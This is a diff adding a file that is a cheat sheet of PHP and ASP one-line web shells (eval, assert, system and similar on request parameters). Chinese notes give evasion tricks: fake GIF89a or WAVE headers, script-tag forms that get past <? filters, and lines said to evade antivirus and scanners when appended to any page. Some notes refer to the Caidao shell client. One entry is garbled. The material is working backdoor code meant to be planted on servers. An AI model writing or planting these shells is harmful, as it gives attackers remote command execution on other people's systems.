@@ -1,0 +1,68 @@
+<?php @eval($_POST['r00ts']);?> 
+<?php phpinfo();?>
+<?php @eval($_POST['cmd']);?>
+<?php @eval($_REQUEST[cmd]);?>
+<?php assert($_REQUEST[cmd]); ?>
+<?php //?cmd=phpinfo() @preg_replace("/abc/e",$_REQUEST['cmd'],"abcd"); ?>
+<?php 
+//?cmd=phpinfo();
+$func =create_function('',$_REQUEST['cmd']);
+$func();
+?>
+木马前面加上音频头：WAVE
+gif头GIF89a
+<?php
+//?func=system&cmd=whoami
+$func=$_GET['func'];
+$cmd=$_GET['cmd'];
+$array[0]=$cmd;
+$new_array=array_map($func,$array);
+//print_r($new_array);
+?>
+
+<?php 
+//?cmd=phpinfo()
+@call_user_func(assert,$_GET['cmd']);
+?>
+
+<?php 
+//?cmd=phpinfo()
+$cmd=$_GET['cmd'];
+$array[0]=$cmd;
+call_user_func_array("assert",$array);
+?>
+
+<?php 
+//?func=system&cmd=whoami
+$cmd=$_GET['cmd'];
+$array1=array($cmd);
+$func =$_GET['func'];
+array_filter($array1,$func);
+?>
+
+<?php usort($_GET,'asse'.'rt');?> php环境>=<5.6才能用
+<?php usort(...$_GET);?>  php环境>=5.6才能用
+<?php eval($_POST1);?> 
+<?php if(isset($_POST['c'])){eval($_POST['c']);}?> 
+<?php system($_REQUEST1);?> 
+<?php ($_=@$_GET1).@$_($_POST1)?> 
+<?php eval_r($_POST1)?> 
+<?php @eval_r($_POST1)?>//容错代码 
+<?php assert($_POST1);?>//使用Lanker一句话客户端的专家模式执行相关的PHP语句 
+<?$_POST['c']($_POST['cc']);?> 
+<?$_POST['c']($_POST['cc'],$_POST['cc'])?> 
+<?php @preg_replace("/[email]/e",$_POST['h'],"error");?>/*使用这个后,使用菜刀一句话客户端在配置连接的时候在"配置"一栏输入*/:<O>h=@eval_r($_POST1);</O> 
+<?php echo `$_GET['r']` ?> 
+
+<script language="php">@eval_r($_POST[cmd])</script> //绕过<?限制的一句话
+
+<?php (])?>   上面这句是防杀防扫的！网上很少人用！可以插在网页任何ASP文件的最底部不会出错，比如 index.asp里面也是可以的！
+
+<?if(isset($_POST['1'])){eval($_POST['1']);}?><?php system ($_REQUEST[1]);?> 
+加了判断的PHP一句话，与上面的ASP一句话相同道理，也是可以插在任何PHP文件 的最底部不会出错！
+
+<%execute request(“class”)%><%'<% loop <%:%><%'<% loop <%:%><%execute request (“class”)%><%execute request(“class”)'<% loop <%:%> 
+无防下载表，有防下载表可尝试插入以下语句突破的一句话 
+
+<%eval(request(“1″)):response.end%> 备份专用
+
